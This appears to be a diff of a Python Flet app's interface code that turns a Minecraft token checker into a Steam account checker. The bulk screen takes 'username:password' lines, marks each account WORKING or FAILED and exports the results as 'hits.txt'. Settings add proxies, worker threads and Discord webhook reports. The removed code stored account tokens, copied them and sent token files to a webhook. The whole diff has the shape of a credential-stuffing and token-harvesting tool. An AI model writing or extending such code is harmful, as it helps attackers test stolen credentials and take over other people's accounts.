+            ft.Divider(height=1, color=th["divider"]),
+        ]
+        if acc and len(g_names) > 5:
+            games_card_items.append(game_search_box)
+        games_card_items.extend([
+            games_col,
+            ft.Row(
+                [
+                    soft_btn(
+                        "Accountinfo.txt",
+                        ICONS.DOWNLOAD,
+                        lambda _: trigger_export(
+                            build_accountinfo_txt(acc) if acc else "",
+                            "Accountinfo.txt",
+                            "Accountinfo.txt",
+                        ),
+                        accent=True,
                     ),
-                    ft.Row(
-                        [
-                            ft.Text("Donut Money", size=12, color=th["text_muted"], weight=ft.FontWeight.W_600),
-                            ft.Text(
-                                f"{money_fmt} ({session['donut'].get('source')})" if session["donut"].get("available") else money_fmt,
-                                size=12,
-                                color=th["text_primary"],
-                                weight=ft.FontWeight.BOLD,
-                            ),
-                        ],
-                        alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
-                    ),
-                    ft.Row(
-                        [
-                            ft.Text("Hypixel / DonutSMP", size=12, color=th["text_muted"], weight=ft.FontWeight.W_600),
-                            ft.Row(
-                                [
-                                    badge_pill(session["results"]["Hypixel"][0]),
-                                    badge_pill(session["results"]["DonutSMP"][0]),
-                                ],
-                                spacing=6,
-                            ),
-                        ],
-                        alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
-                    ),
-                    ft.Row(
-                        [
-                            ft.ElevatedButton(
-                                "Export capes.txt",
-                                icon=ICONS.DOWNLOAD,
-                                bgcolor=th["accent_soft"],
-                                color=th["accent"],
-                                expand=True,
-                                on_click=lambda _: export_capes_txt(),
-                            ),
-                            ft.ElevatedButton(
-                                "Ban Check",
-                                icon=ICONS.SHIELD,
-                                bgcolor=th["surface_subtle"],
-                                color=th["text_primary"],
-                                expand=True,
-                                on_click=lambda _: switch_tab(2),
-                            ),
-                        ],
-                        spacing=10,
+                    soft_btn(
+                        "Send CV2",
+                        ICONS.SEND,
+                        lambda _: (
+                            toast("Check an account first.", "#D97706")
+                            if not acc
+                            else (
+                                toast("Set your Discord Webhook URL in Settings first.", "#D97706")
+                                if not (webhook_cfg.get("url") or "").strip().startswith("http")
+                                else threading.Thread(
+                                    target=lambda: toast(
+                                        send_steam_cv2_webhook(webhook_cfg["url"], "Manual CV2 Report", account=acc, emojis=cv2_emojis)[1],
+                                        "#059669",
+                                    ),
+                                    daemon=True,
+                                ).start()
+                            )
+                        ),
                     ),
                 ],
-                spacing=10,
-            )
-        )
+                spacing=8,
+            ),
+        ])
 
         return ft.Column(
             [
-                section_label("CATEGORY 1 • SINGLE TOKEN CHECK"),
+                section_label("STEAM CHECK", ICONS.BOLT),
                 hero,
-                input_card,
-                details_card,
+                glass_card(
+                    ft.Column(
+                        [
+                            inp,
+                            gradient_btn(
+                                "Check Account & Games" if not single_state["busy"] else "Checking Steam...",
+                                ICONS.BOLT,
+                                ["#0284C7", "#2563EB", "#4F46E5"],
+                                run_single_check,
+                                loading=single_state["busy"],
+                            ),
+                            fb,
+                        ],
+                        spacing=10,
+                    )
+                ),
+                metrics_card,
+                stats_card,
+                glass_card(ft.Column(games_card_items, spacing=10)),
             ],
             spacing=12,
             scroll=ft.ScrollMode.AUTO,
         )
 
-    def build_multi_screen():
+    def build_bulk_screen():
         th = T()
-        prog_val = (multi_state["processed"] / multi_state["total"]) if multi_state["total"] > 0 else 0.0
+        prog = (bulk_state["processed"] / bulk_state["total"]) if bulk_state["total"] > 0 else 0.0
 
-        multi_input = glass_input(
-            "Multiple Authorized Entries (One per line)",
-            value=multi_state["raw_input"],
-            hint="Paste entries or import a .txt file...",
+        def _on_bulk_text_change(e):
+            bulk_state["raw_input"] = e.control.value or ""
+            bulk_state["file_entries"] = []
+
+        inp = glass_input(
+            "Bulk Steam Accounts (1 per line)",
+            value=bulk_state["raw_input"],
+            hint="Paste SteamID64, Profile URLs, Vanity names, or username:password lines...",
             multiline=True,
-            min_lines=4,
-            max_lines=7,
-            on_change=lambda e: multi_state.__setitem__("raw_input", e.control.value or ""),
+            min_lines=5,
+            max_lines=8,
+            on_change=_on_bulk_text_change,
         )
 
-        result_cards = []
-        if not multi_state["results"]:
-            result_cards.append(
+        cards = []
+        if not bulk_state["results"]:
+            cards.append(
                 glass_card(
                     ft.Column(
                         [
-                            ft.Icon(ICONS.LAYERS_OUTLINED, size=32, color=th["text_muted"]),
-                            ft.Text("No Multi-Check Results Yet", size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                            ft.Text("Import a .txt file or paste entries above, then tap Start Multi Check.", size=11, color=th["text_muted"], text_align=ft.TextAlign.CENTER),
+                            ft.Container(
+                                width=52,
+                                height=52,
+                                border_radius=16,
+                                bgcolor=th["accent_soft"],
+                                alignment=ft.alignment.center,
+                                content=ft.Icon(ICONS.LAYERS_OUTLINED, color=th["accent"], size=26),
+                            ),
+                            ft.Text("No Bulk Results Yet", size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                            ft.Text(
+                                "Paste Steam accounts or import a .txt file above, then tap Start Bulk Check.",
+                                size=11,
+                                color=th["text_muted"],
+                                text_align=ft.TextAlign.CENTER,
+                            ),
                         ],
                         horizontal_alignment=ft.CrossAxisAlignment.CENTER,
                         spacing=6,
                     ),
-                    padding=18,
+                    padding=20,
                 )
             )
         else:
-            for item in multi_state["results"]:
-                ok = item["ok"]
-                result_cards.append(
+            for r in bulk_state["results"]:
+                cards.append(
                     glass_card(
                         ft.Row(
                             [
-                                ft.Icon(
-                                    ICONS.CHECK_CIRCLE if ok else ICONS.CANCEL,
-                                    color="#10B981" if ok else "#EF4444",
-                                    size=20,
+                                ft.Container(
+                                    width=4,
+                                    height=44,
+                                    border_radius=99,
+                                    bgcolor="#10B981" if r["ok"] else "#EF4444",
                                 ),
                                 ft.Column(
                                     [
-                                        ft.Text(item["name"], size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                                        ft.Text(item["detail"], size=11, color=th["text_secondary"]),
+                                        ft.Text(r["name"], size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                                        ft.Text(f"{r['sid']} • {r['games']} games", size=10, color=th["text_muted"]),
+                                        ft.Text(r["preview"], size=11, color=th["text_secondary"]),
                                     ],
                                     spacing=1,
                                     expand=True,
                                 ),
-                                badge_pill("VALID" if ok else "FAILED", "UNBANNED" if ok else "BANNED"),
+                                badge_pill("WORKING" if r["ok"] else "FAILED", ok=r["ok"]),
                             ],
                             spacing=10,
                         ),
                         padding=12,
+                        radius=16,
                     )
                 )
 
         return ft.Column(
             [
-                section_label("CATEGORY 2 • MULTI TOKEN CHECK"),
+                section_label("BULK CHECK", ICONS.LAYERS),
                 glass_card(
                     ft.Column(
                         [
-                            ft.Row(
-                                [
-                                    ft.ElevatedButton(
-                                        "Import .txt",
-                                        icon=ICONS.UPLOAD_FILE,
-                                        bgcolor=th["accent_soft"],
-                                        color=th["accent"],
-                                        expand=True,
-                                        on_click=lambda _: bulk_picker.pick_files(
-                                            dialog_title="Select .txt File",
-                                            allow_multiple=False,
-                                            allowed_extensions=["txt"],
-                                        ),
-                                    ),
-                                    ft.ElevatedButton(
-                                        "Clear Queue",
-                                        icon=ICONS.CLEAR_ALL,
-                                        bgcolor=th["surface_subtle"],
-                                        color=th["text_primary"],
-                                        expand=True,
-                                        on_click=lambda _: (
-                                            multi_state.update({"raw_input": "", "results": [], "processed": 0, "total": 0, "success": 0, "failed": 0, "file_label": "Cleared."}),
-                                            render_active_screen(),
-                                        ),
-                                    ),
-                                ],
-                                spacing=10,
-                            ),
-                            ft.Text(multi_state["file_label"], size=11, color=th["text_muted"]),
-                            multi_input,
-                            ft.Row(
-                                [
-                                    stat_tile("PROCESSED", f"{multi_state['processed']}/{multi_state['total']}"),
-                                    stat_tile("SUCCESS", str(multi_state["success"]), "#10B981"),
-                                    stat_tile("FAILED", str(multi_state["failed"]), "#EF4444"),
-                                ],
-                                spacing=8,
-                            ),
-                            ft.ProgressBar(
-                                value=prog_val if multi_state["total"] > 0 else None,
-                                color=th["accent"],
-                                bgcolor=th["surface_subtle"],
-                                visible=multi_state["active"] or multi_state["processed"] > 0,
-                                border_radius=8,
-                            ),
-                            ft.Text(multi_state["status_msg"], size=12, color=th["text_secondary"], weight=ft.FontWeight.W_600),
+                            inp,
+                            ft.Text(bulk_state["file_label"], size=11, color=th["text_muted"]),
                             ft.Row(
                                 [
                                     ft.Container(
                                         expand=True,
                                         content=gradient_btn(
-                                            "Start Multi Check" if not multi_state["active"] else "Checking...",
+                                            "Start Bulk Check" if not bulk_state["active"] else "Checking...",
                                             ICONS.PLAY_ARROW,
-                                            ["#4F46E5", "#06B6D4"],
-                                            run_multi_check,
-                                            loading=multi_state["active"],
+                                            ["#0284C7", "#2563EB", "#4F46E5"],
+                                            run_bulk_check,
+                                            loading=bulk_state["active"],
                                         ),
                                     ),
-                                    ft.ElevatedButton(
-                                        "Cancel",
-                                        icon=ICONS.STOP,
-                                        bgcolor="#1FEF4444",
-                                        color="#EF4444",
-                                        height=46,
-                                        disabled=not multi_state["active"],
-                                        on_click=cancel_multi_check,
+                                    soft_btn(
+                                        "Stop",
+                                        ICONS.STOP,
+                                        lambda _: (bulk_state.__setitem__("cancel", True), render_active_screen()),
+                                        danger=True,
+                                        expand=False,
+                                        disabled=not bulk_state["active"],
                                     ),
                                 ],
                                 spacing=8,
                             ),
-                        ],
-                        spacing=10,
-                    )
-                ),
-                section_label("PROCESSED RESULTS"),
-                *result_cards,
-            ],
-            spacing=12,
-            scroll=ft.ScrollMode.AUTO,
-        )
-
-    def build_ban_screen():
-        th = T()
-
-        def server_card(title, host_label, key_name):
-            tag, detail, proto, ping = session["results"][key_name]
-            _, _, border_c = tag_colors(tag)
-            is_chk = tag == "CHECKING"
-            clean_detail = detail if is_chk else format_ban_reason(detail, tag)
-            meta = f"{host_label} • proto {proto} • {ping}" if proto != "—" else host_label
-            return glass_card(
-                ft.Column(
-                    [
-                        ft.Row(
-                            [
-                                ft.Column(
-                                    [
-                                        ft.Text(title, size=15, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                                        ft.Text(meta, size=11, color=th["text_muted"]),
-                                    ],
-                                    spacing=1,
-                                    expand=True,
-                                ),
-                                badge_pill(tag),
-                            ]
-                        ),
-                        ft.ProgressBar(color=th["accent"], bgcolor=th["surface_subtle"], visible=is_chk, border_radius=8),
-                        ft.Container(
-                            bgcolor=th["surface_subtle"],
-                            border_radius=12,
-                            padding=12,
-                            width=float("inf"),
-                            content=ft.Text(clean_detail, size=12, color=th["text_secondary"]),
-                        ),
-                    ],
-                    spacing=10,
-                ),
-                border_color=border_c if tag != "IDLE" else th["glass_border"],
-            )
-
-        custom_field = glass_input(
-            "Custom Java Server IP",
-            value=session["custom_host"],
-            hint="e.g. play.minemen.club or ip:25565",
-            on_change=lambda e: session.__setitem__("custom_host", e.control.value or ""),
-            prefix_icon=ICONS.DNS,
-        )
-        c_tag, c_detail, c_proto, c_ping = session["results"]["Custom"]
-
-        return ft.Column(
-            [
-                section_label("INDEPENDENT BAN CHECK"),
-                glass_card(
-                    ft.Row(
-                        [
-                            ft.Icon(ICONS.SHIELD, color=th["accent"], size=22),
-                            ft.Column(
+                            ft.Row(
                                 [
-                                    ft.Text(
-                                        f"Active Account: {session['name']}" if session["name"] else "No Active Account",
-                                        size=13,
-                                        weight=ft.FontWeight.BOLD,
-                                        color=th["text_primary"],
+                                    soft_btn(
+                                        "Import .txt",
+                                        ICONS.UPLOAD_FILE,
+                                        lambda _: bulk_picker.pick_files(dialog_title="Import .txt", allow_multiple=False, allowed_extensions=["txt"]),
+                                        accent=True,
                                     ),
-                                    ft.Text(
-                                        session["uuid"] or "Authorize an account in Single Check to run ban tests.",
-                                        size=11,
-                                        color=th["text_muted"],
+                                    soft_btn(
+                                        "Export hits.txt",
+                                        ICONS.DOWNLOAD,
+                                        lambda _: trigger_export(
+                                            build_hits_txt_export(bulk_state["hits"] or bulk_state["results"])
+                                            or (
+                                                "\n".join(
+                                                    f"{r['name']} | {r['sid']} | {'WORKING' if r['ok'] else 'FAILED'} | Games: {r['games']} | {r['preview']}"
+                                                    for r in bulk_state["results"]
+                                                ) + ("\n" if bulk_state["results"] else "")
+                                            ),
+                                            "hits.txt report",
+                                            "hits.txt",
+                                        ),
+                                    ),
+                                    soft_btn(
+                                        "Clear",
+                                        ICONS.CLEAR_ALL,
+                                        lambda _: (
+                                            bulk_state.update({"raw_input": "", "file_entries": [], "file_label": "No file loaded • 1 SteamID64 / URL / Vanity / username:password per line (.txt)", "results": [], "hits": [], "processed": 0, "total": 0, "working": 0, "failed": 0, "total_games": 0, "status_msg": "Cleared."}),
+                                            render_active_screen(),
+                                        ),
+                                        danger=True,
+                                        expand=False,
                                     ),
                                 ],
-                                spacing=1,
-                                expand=True,
+                                spacing=6,
                             ),
+                            ft.Row(
+                                [
+                                    stat_tile("TOTAL", f"{bulk_state['processed']}/{bulk_state['total']}", icon=ICONS.LIST_ALT),
+                                    stat_tile("WORKING", str(bulk_state["working"]), "#10B981", icon=ICONS.CHECK_CIRCLE_OUTLINE),
+                                    stat_tile("FAILED", str(bulk_state["failed"]), "#EF4444", icon=ICONS.ERROR_OUTLINE),
+                                    stat_tile("GAMES", str(bulk_state["total_games"]), "#38BDF8", icon=ICONS.GAMES),
+                                ],
+                                spacing=6,
+                            ),
+                            ft.ProgressBar(
+                                value=prog if bulk_state["total"] > 0 else None,
+                                color=th["accent"],
+                                bgcolor=th["surface_subtle"],
+                                border_radius=8,
+                                visible=bulk_state["active"] or bulk_state["processed"] > 0,
+                            ),
+                            ft.Text(bulk_state["status_msg"], size=12, color=th["text_secondary"], weight=ft.FontWeight.W_600),
                         ],
                         spacing=10,
                     ),
-                    padding=14,
+                    padding=15,
                 ),
-                server_card("Hypixel", "mc.hypixel.net:25565", "Hypixel"),
-                server_card("DonutSMP", "donutsmp.net:25565", "DonutSMP"),
-                gradient_btn(
-                    "Run Live Ban Check" if not session["ban_busy"] else "Running Live Handshakes...",
-                    ICONS.SHIELD,
-                    ["#4F46E5", "#06B6D4"],
-                    run_ban_check,
-                    loading=session["ban_busy"],
-                ),
-                section_label("CUSTOM SERVER HANDSHAKE"),
-                glass_card(
-                    ft.Column(
-                        [
-                            ft.Row([ft.Container(custom_field, expand=True), badge_pill(c_tag)], spacing=8),
-                            ft.ProgressBar(color=th["accent_2"], bgcolor=th["surface_subtle"], visible=(c_tag == "CHECKING"), border_radius=8),
-                            ft.Container(
-                                bgcolor=th["surface_subtle"],
-                                border_radius=12,
-                                padding=10,
-                                width=float("inf"),
-                                content=ft.Text(
-                                    f"{format_ban_reason(c_detail, c_tag)} (proto {c_proto}, {c_ping})" if c_proto != "—" else c_detail,
-                                    size=12,
-                                    color=th["text_secondary"],
-                                ),
-                            ),
-                            ft.ElevatedButton(
-                                "Check Custom Server",
-                                icon=ICONS.PLAY_ARROW,
-                                bgcolor=th["accent_soft"],
-                                color=th["accent"],
-                                width=float("inf"),
-                                on_click=run_custom_ban_check,
-                            ),
-                        ],
-                        spacing=10,
-                    )
-                ),
+                section_label("BULK RESULTS", ICONS.FACT_CHECK),
+                *cards,
             ],
             spacing=12,
             scroll=ft.ScrollMode.AUTO,
@@ -2578,249 +3536,111 @@ def main(page: ft.Page):
 
     def build_saved_screen():
         th = T()
-        cat = vault_state["category"]
-        q = vault_state["query"].lower()
+        mode = saved_filter["mode"]
+        rows = saved_db.list_results(filter_mode=mode, limit=100)
 
-        def seg_btn(label, key):
-            active = cat == key
-            ctrl = ft.Container(
-                expand=True,
-                alignment=ft.alignment.center,
-                padding=ft.padding.symmetric(vertical=10),
-                border_radius=12,
-                bgcolor=th["accent"] if active else "transparent",
-                animate=ft.Animation(220, "easeOut"),
-                ink=True,
-                content=ft.Text(
-                    label,
-                    size=12,
-                    weight=ft.FontWeight.BOLD,
-                    color="#FFFFFF" if active else th["text_secondary"],
-                ),
-            )
-            ctrl.on_click = lambda _: (vault_state.__setitem__("category", key), render_active_screen())
-            return ctrl
+        def _set_filter(m):
+            saved_filter["mode"] = m
+            render_active_screen()
 
-        filtered = []
-        for idx, item in enumerate(saved_tokens):
-            uname = (item.get("name") or "").lower()
-            uid = (item.get("uuid") or "").lower()
-            ht = item.get("hypixel_tag", "IDLE")
-            dt = item.get("donut_tag", "IDLE")
-            if q and (q not in uname and q not in uid):
-                continue
-            if cat == "BANNED" and not (ht in ("BANNED", "BLOCKED") or dt in ("BANNED", "BLOCKED")):
-                continue
-            if cat == "UNBANNED" and not (ht == "UNBANNED" or dt == "UNBANNED"):
-                continue
-            filtered.append((idx, item))
+        def _export_row(row_dict):
+            try:
+                acc_obj = json.loads(row_dict.get("report_json") or "{}")
+            except Exception:
+                acc_obj = row_dict
+            trigger_export(build_accountinfo_txt(acc_obj), "Accountinfo.txt", "Accountinfo.txt")
 
-        cards_col = []
-        if not filtered:
-            cards_col.append(
+        cards = []
+        if not rows:
+            cards.append(
                 glass_card(
                     ft.Column(
                         [
-                            ft.Container(
-                                width=54,
-                                height=54,
-                                border_radius=16,
-                                bgcolor=th["accent_soft"],
-                                alignment=ft.alignment.center,
-                                content=ft.Icon(ICONS.BOOKMARK_BORDER, size=28, color=th["accent"]),
-                            ),
-                            ft.Text(f"No {cat.title()} Saved Results", size=15, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                            ft.Text(
-                                "Accounts verified in Single Check, Multi Check, or Ban Check will appear here automatically.",
-                                size=12,
-                                color=th["text_muted"],
-                                text_align=ft.TextAlign.CENTER,
-                            ),
+                            ft.Icon(ICONS.BOOKMARK_BORDER, color=th["accent"], size=30),
+                            ft.Text("No Saved Results", size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                            ft.Text("Checked accounts are automatically saved in SQLite and preserved across APK updates.", size=11, color=th["text_muted"], text_align=ft.TextAlign.CENTER),
                         ],
                         horizontal_alignment=ft.CrossAxisAlignment.CENTER,
-                        spacing=8,
+                        spacing=6,
                     ),
-                    padding=24,
+                    padding=20,
                 )
             )
         else:
-            for real_idx, item in filtered:
-                uname = item.get("name", "Unknown")
-                uid = item.get("uuid", "—")
-                raw_uid = uid.replace("-", "")
-                ht = item.get("hypixel_tag", "IDLE")
-                dt = item.get("donut_tag", "IDLE")
-                capes = item.get("capes", []) or []
-                money = item.get("donut_money", "Unavailable")
-                saved_at = item.get("saved_at", "—")
-
-                def _make_load(entry):
-                    def _fn(e):
-                        session["token"] = entry.get("token")
-                        session["name"] = entry.get("name")
-                        session["uuid"] = entry.get("uuid")
-                        session["capes"] = list(entry.get("capes", []) or [])
-                        session["donut"] = {
-                            "available": entry.get("donut_money", "Unavailable") != "Unavailable",
-                            "money_fmt": entry.get("donut_money", "Unavailable"),
-                            "shards_fmt": entry.get("donut_shards", "—"),
-                        }
-                        session["status"] = "Loaded from Vault"
-                        session["results"]["Hypixel"] = (entry.get("hypixel_tag", "IDLE"), entry.get("hypixel_detail", "Loaded."), "—", "—")
-                        session["results"]["DonutSMP"] = (entry.get("donut_tag", "IDLE"), entry.get("donut_detail", "Loaded."), "—", "—")
-                        render_shell_header()
-                        toast(f"Loaded {entry.get('name')}!", "#059669")
-                        switch_tab(0)
-                    return _fn
-
-                def _send_saved_entry_wh(en):
-                    if not webhook_cfg["url"]:
-                        toast("Set your Webhook URL in Settings first.", "#D97706")
-                        switch_tab(4)
-                        return
-                    toast("Sending CV2 panel + token file...")
-
-                    def _w():
-                        ok, msg = send_discord_cv2_webhook(
-                            webhook_cfg["url"],
-                            category="Saved Vault Send",
-                            display_name=en.get("name", "Unknown"),
-                            account_id=en.get("uuid", "—"),
-                            token=en.get("token", ""),
-                            account_status="Saved Account",
-                            hyp_res=(en.get("hypixel_tag", "IDLE"), en.get("hypixel_detail", "Not checked")),
-                            don_res=(en.get("donut_tag", "IDLE"), en.get("donut_detail", "Not checked")),
-                            capes=en.get("capes", []),
-                            donut_stats={"money_fmt": en.get("donut_money", "Unavailable"), "shards_fmt": en.get("donut_shards", "—")},
-                            emojis=cv2_emojis,
-                            attach_token_file=app_settings["attach_token_file"],
-                        )
-                        toast(msg, "#059669" if ok else "#DC2626")
-
-                    threading.Thread(target=_w, daemon=True).start()
-
-                def _make_del(i_idx, u_name):
-                    def _fn(e):
-                        if 0 <= i_idx < len(saved_tokens):
-                            saved_tokens.pop(i_idx)
-                            persist_saved_tokens()
-                            render_active_screen()
-                            toast(f"Removed {u_name}.", "#DC2626")
-                    return _fn
-
-                cards_col.append(
+            for r in rows:
+                is_banned = (r.get("vac_bans", 0) > 0) or (r.get("game_bans", 0) > 0) or str(r.get("trade_ban", "")).startswith("Yes")
+                cards.append(
                     glass_card(
                         ft.Column(
                             [
                                 ft.Row(
                                     [
-                                        ft.Image(
-                                            src=f"https://mc-heads.net/avatar/{raw_uid}/96",
-                                            width=44,
-                                            height=44,
-                                            border_radius=12,
-                                            fit=ft.ImageFit.COVER,
-                                        ),
                                         ft.Column(
                                             [
-                                                ft.Text(uname, size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                                                ft.Text(uid, size=10, color=th["text_muted"], selectable=True),
-                                                ft.Text(f"Capes: {len(capes)} • Donut: {money} • {saved_at}", size=10, color=th["text_secondary"]),
+                                                ft.Text(r.get("persona_name") or r.get("steamid64"), size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                                                ft.Text(
+                                                    f"{r.get('steamid64')} • Lvl {r.get('level', -1) if r.get('level', -1) >= 0 else 'N/A'} • {r.get('country', 'Not Set')}",
+                                                    size=10,
+                                                    color=th["text_muted"],
+                                                ),
                                             ],
                                             spacing=1,
                                             expand=True,
                                         ),
-                                    ],
-                                    spacing=10,
-                                ),
-                                ft.Row(
-                                    [
-                                        ft.Container(expand=True, content=badge_pill(f"Hypixel: {ht}", ht)),
-                                        ft.Container(expand=True, content=badge_pill(f"Donut: {dt}", dt)),
+                                        badge_pill("BANNED" if is_banned else "CLEAN", ok=not is_banned),
                                     ],
                                     spacing=8,
                                 ),
+                                ft.Text(
+                                    f"Games: {r.get('games_count', 0)} (Paid {r.get('paid_count', 0)} / Free {r.get('free_count', 0)}) • "
+                                    f"VAC: {r.get('vac_bans', 0)} • Trade: {r.get('trade_ban', 'No')} • {r.get('classification_label', 'Basic')}",
+                                    size=11,
+                                    color=th["text_secondary"],
+                                ),
                                 ft.Row(
                                     [
-                                        ft.ElevatedButton(
-                                            "Load",
-                                            icon=ICONS.LOGIN,
-                                            bgcolor=th["accent_soft"],
-                                            color=th["accent"],
-                                            expand=True,
-                                            on_click=_make_load(item),
-                                        ),
-                                        ft.IconButton(
-                                            icon=ICONS.CONTENT_COPY,
-                                            icon_color=th["text_primary"],
-                                            tooltip="Copy Token",
-                                            on_click=lambda _, t_v=item.get("token", ""), u_n=uname: copy_text(t_v, f"Token ({u_n})", sensitive=True),
-                                        ),
-                                        ft.IconButton(
-                                            icon=ICONS.SEND,
-                                            icon_color=th["accent"],
-                                            tooltip="Send CV2 Webhook",
-                                            on_click=lambda _, en=item: _send_saved_entry_wh(en),
-                                        ),
-                                        ft.IconButton(
-                                            icon=ICONS.DOWNLOAD,
-                                            icon_color=th["text_primary"],
-                                            tooltip="Export capes.txt",
-                                            on_click=lambda _, c=capes: export_capes_txt(c),
-                                        ),
-                                        ft.IconButton(
-                                            icon=ICONS.DELETE_OUTLINE,
-                                            icon_color="#EF4444",
-                                            tooltip="Delete",
-                                            on_click=_make_del(real_idx, uname),
-                                        ),
+                                        soft_btn("Accountinfo.txt", ICONS.DOWNLOAD, lambda _, rr=r: _export_row(rr), accent=True),
+                                        soft_btn("Delete", ICONS.DELETE_OUTLINE, lambda _, sid=r.get("steamid64"): (saved_db.delete_result(sid), render_active_screen(), toast("Removed from saved.")), danger=True, expand=False),
                                     ],
-                                    spacing=4,
+                                    spacing=6,
                                 ),
                             ],
-                            spacing=10,
+                            spacing=6,
                         ),
-                        padding=14,
+                        padding=12,
+                        radius=16,
                     )
                 )
 
         return ft.Column(
             [
-                ft.Row(
-                    [
-                        section_label(f"SAVED RESULTS ({len(filtered)}/{len(saved_tokens)})"),
-                        ft.IconButton(
-                            icon=ICONS.REFRESH,
-                            icon_color=th["accent"],
-                            icon_size=20,
-                            tooltip="Refresh Vault",
-                            on_click=lambda _: (load_encrypted_data(), render_active_screen(), toast("Saved results refreshed!")),
-                        ),
-                    ],
-                    alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
-                ),
+                section_label("SAVED RESULTS (SQLITE v2)", ICONS.BOOKMARK),
                 glass_card(
-                    ft.Row(
+                    ft.Column(
                         [
-                            seg_btn("All", "ALL"),
-                            seg_btn("Banned", "BANNED"),
-                            seg_btn("Unbanned", "UNBANNED"),
+                            ft.Row(
+                                [
+                                    soft_btn("All", ICONS.LIST, lambda _: _set_filter("all"), accent=mode == "all"),
+                                    soft_btn("Banned", ICONS.GAVEL, lambda _: _set_filter("banned"), accent=mode == "banned"),
+                                    soft_btn("Unbanned", ICONS.VERIFIED_USER, lambda _: _set_filter("unbanned"), accent=mode == "unbanned"),
+                                ],
+                                spacing=6,
+                            ),
+                            ft.Row(
+                                [
+                                    ft.Text(f"Showing {len(rows)} saved account(s)", size=11, color=th["text_muted"], expand=True),
+                                    soft_btn("Clear All", ICONS.DELETE_SWEEP, lambda _: (saved_db.clear_all(), render_active_screen(), toast("Saved results cleared.")), danger=True, expand=False),
+                                ],
+                                alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
+                            ),
                         ],
-                        spacing=4,
+                        spacing=8,
                     ),
-                    padding=6,
-                    radius=16,
+                    padding=12,
                 ),
-                glass_input(
-                    "Search Saved Accounts",
-                    value=vault_state["query"],
-                    hint="Filter by username or UUID...",
-                    prefix_icon=ICONS.SEARCH,
-                    on_change=lambda e: (vault_state.__setitem__("query", e.control.value or ""), render_active_screen()),
-                ),
-                *cards_col,
+                *cards,
             ],
-            spacing=12,
+            spacing=10,
             scroll=ft.ScrollMode.AUTO,
         )
 
@@ -2828,277 +3648,257 @@ def main(page: ft.Page):
         th = T()
         is_dark = theme_state["name"] == "dark"
 
-        def set_theme(mode_name):
-            if theme_state["name"] == mode_name:
+        def set_theme(m):
+            if theme_state["name"] == m:
                 return
-            theme_state["name"] = mode_name
-            storage_set(STORAGE_KEY_THEME, mode_name)
+            theme_state["name"] = m
+            storage_set(STORAGE_KEY_THEME, m)
             apply_theme_global()
-            toast(f"Switched to {mode_name.title()} Mode!", "#4F46E5")
+            toast(f"Switched to {m.title()} Mode!")
 
-        wh_input = glass_input(
-            "Webhook URL (Encrypted)",
-            value=webhook_cfg["url"],
-            hint="https://discord.com/api/webhooks/...",
-            password=True,
-            prefix_icon=ICONS.LINK,
-        )
-        wh_sw = ft.Switch(label="Enable CV2 Webhook Auto-Send", value=app_settings["webhook_enabled"], active_color=th["accent"])
-        tok_file_sw = ft.Switch(label="Attach [username-token.txt] File", value=app_settings["attach_token_file"], active_color="#10B981")
-        multi_each_sw = ft.Switch(label="Multi Check: Send Each Valid Hit", value=app_settings["multi_send_each"], active_color="#06B6D4")
-        autosave_sw = ft.Switch(label="Auto-Save Verified Accounts", value=app_settings["auto_save_full"], active_color="#10B981")
-        clip_sw = ft.Switch(label="Auto-Wipe Clipboard (30s)", value=app_settings["auto_clear_clip"], active_color="#06B6D4")
-        guard_sw = ft.Switch(label="Secret Exposure Redaction Guard", value=app_settings["secret_guard"], active_color="#F59E0B")
+        wh_input = glass_input("Your Discord CV2 Webhook URL", value=webhook_cfg["url"], hint="https://discord.com/api/webhooks/...", password=True, prefix_icon=ICONS.LINK)
+        wh_sw = ft.Switch(label="Auto-Send CV2 Webhook Reports", value=app_settings["webhook_enabled"], active_color=th["accent"])
+        api_input = glass_input("Optional Steam Web API Key (Faster Checking)", value=steam_api_cfg["key"], hint="Optional • leave blank for keyless mode", password=True, prefix_icon=ICONS.VPN_KEY)
 
-        emoji_inputs = {}
-        emoji_grid_rows = []
-        pairs = list(EMOJI_LABELS)
-        for i in range(0, len(pairs), 2):
-            row_ctrls = []
-            for key, lbl in pairs[i:i + 2]:
-                tf = glass_input(lbl, value=cv2_emojis.get(key, DEFAULT_CV2_EMOJIS[key]), hint="Emoji or <:name:id>")
-                emoji_inputs[key] = tf
-                row_ctrls.append(ft.Container(content=tf, expand=True))
-            emoji_grid_rows.append(ft.Row(row_ctrls, spacing=8))
+        emoji_fields = {
+            k: glass_input(EMOJI_LABELS[k], value=cv2_emojis.get(k, DEFAULT_CV2_EMOJIS[k]), hint="Unicode or <:name:id>")
+            for k in DEFAULT_CV2_EMOJIS
+        }
 
+        key_input = glass_input("Login Key (4–8 Characters)", hint="Optional app lock key", password=True, prefix_icon=ICONS.LOCK)
+        px_input = glass_input("Single Proxy URL (host:port:user:pass or http://...)", value=proxy_cfg["url"], hint="Optional • leave blank for direct", password=True, prefix_icon=ICONS.VPN_LOCK)
+        workers_input = glass_input("Workers", value=str(app_settings["workers"]), hint="1-16")
+        delay_input = glass_input("Delay (s)", value=str(app_settings["check_delay"]), hint="0.6")
+        timeout_input = glass_input("Timeout (s)", value=str(app_settings["timeout"]), hint="20")
+        lvl_thresh_input = glass_input("Level Milestone >=", value=str(app_settings["level_threshold"]), hint="10")
+        paid_thresh_input = glass_input("Paid Games Milestone >=", value=str(app_settings["paid_threshold"]), hint="10")
+        gh_repo_input = glass_input("GitHub Update Repo (owner/repo)", value=app_settings["github_repo"], hint="BabaTotka/Tk-checker", prefix_icon=ICONS.CODE)
+        gh_tok_input = glass_input("Optional GitHub Token (For Private Repo Updates)", value=gh_cfg["token"], hint="Leave blank if repo is public", password=True, prefix_icon=ICONS.VPN_KEY)
 
-
-        key_input = glass_input(
-            "Login Key (4–8 Characters)",
-            hint="Enter new 4–8 char key",
-            password=True,
-            prefix_icon=ICONS.LOCK,
-        )
